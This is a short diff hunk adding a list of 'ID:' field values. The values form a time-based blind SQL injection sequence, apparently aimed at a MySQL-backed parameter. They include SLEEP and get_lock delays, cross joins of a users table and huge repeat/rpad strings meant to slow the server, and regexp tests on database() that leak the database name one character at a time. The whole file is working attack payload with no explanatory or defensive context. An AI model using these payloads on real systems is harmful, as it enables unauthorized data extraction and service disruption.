@@ -1,0 +1,21 @@
+ID:1
+ID:1' AND SLEEP(5)-- -
+ID:1
+ID:1' AND SLEEP(3)-- -
+ID:1
+ID:1
+ID:a'||'1
+ID:a'||'a
+ID:a'||'a
+ID:a'||get_lock('x',3)||'a
+ID:a'||'sleep'||'a
+ID:a'||`sleep`(3)||'a
+ID:a'||(select count(*) from users a,users b,users c,users d)||'a
+ID:a'||(select count(*) from users a,users b,users c,users d,users e,users f)||'a
+ID:a'||(select count(*) from users a,users b,users c,users d,users e,users f,users g)||'a
+ID:a'||repeat('a',20000000)||'a
+ID:a'||rpad('a',30000000,'b')||'a
+ID:a'||`sleep`(1)||'a
+ID:a'||`sleep`(0)||'a
+ID:a'||if(database() regexp '^s',`sleep`(1),0)||'a
+ID:a'||if(database() regexp '^z',`sleep`(1),0)||'a
